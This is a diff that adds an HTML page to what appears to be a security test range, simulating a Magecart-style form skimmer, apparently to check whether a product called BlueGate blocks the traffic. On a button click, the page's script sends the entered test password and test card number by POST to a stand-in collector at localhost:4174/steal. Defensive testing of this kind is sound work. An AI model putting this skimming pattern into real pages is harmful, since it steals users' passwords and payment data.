@@ -1,0 +1,46 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <title>場景 5：Magecart 表單側錄模擬</title>
+  <style>
+    body { font-family: sans-serif; background: #0f172a; color: #f8fafc; max-width: 720px; margin: 40px auto; padding: 0 20px; }
+    input { display: block; width: 100%; max-width: 340px; padding: 10px; margin: 8px 0 14px; border-radius: 8px; border: 1px solid #334155; background: #1e293b; color: #fff; }
+    button { padding: 10px 16px; border-radius: 8px; border: none; background: #dc2626; color: #fff; font-weight: 700; cursor: pointer; }
+    a { color: #38bdf8; }
+    #out { margin-top: 14px; font-family: monospace; color: #fde68a; }
+  </style>
+</head>
+<body>
+  <p><a href="/">← 返回靶場首頁</a></p>
+  <h2>場景 5：Magecart 帳密／刷卡表單側錄模擬</h2>
+  <p>輸入測試密碼或測試卡號（例如 <code>4111 1111 1111 1111</code>），點擊按鈕後模擬被植入的惡意 JS 將資料偷傳至跨站伺服器 <code>http://localhost:4174/steal</code>。</p>
+
+  <label>測試密碼：</label>
+  <input id="inp-pass" type="password" placeholder="輸入至少 6 碼測試密碼" />
+
+  <label>測試信用卡號（Luhn 有效測試卡）：</label>
+  <input id="inp-card" type="text" placeholder="4111 1111 1111 1111" />
+
+  <button id="btn-steal">模擬惡意腳本跨站竊取資料</button>
+  <div id="out"></div>
+
+  <script>
+    document.getElementById('btn-steal').addEventListener('click', async () => {
+      const out = document.getElementById('out');
+      const pass = document.getElementById('inp-pass').value;
+      const card = document.getElementById('inp-card').value;
+      try {
+        await fetch('http://localhost:4174/steal', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ pass, card })
+        });
+        out.textContent = '⚠️ 惡意傳輸成功送達（BlueGate 未攔截）';
+      } catch (err) {
+        out.textContent = '✅ BlueGate 成功阻斷跨站表單竊資：' + err.message;
+      }
+    });
+  </script>
+</body>
+</html>
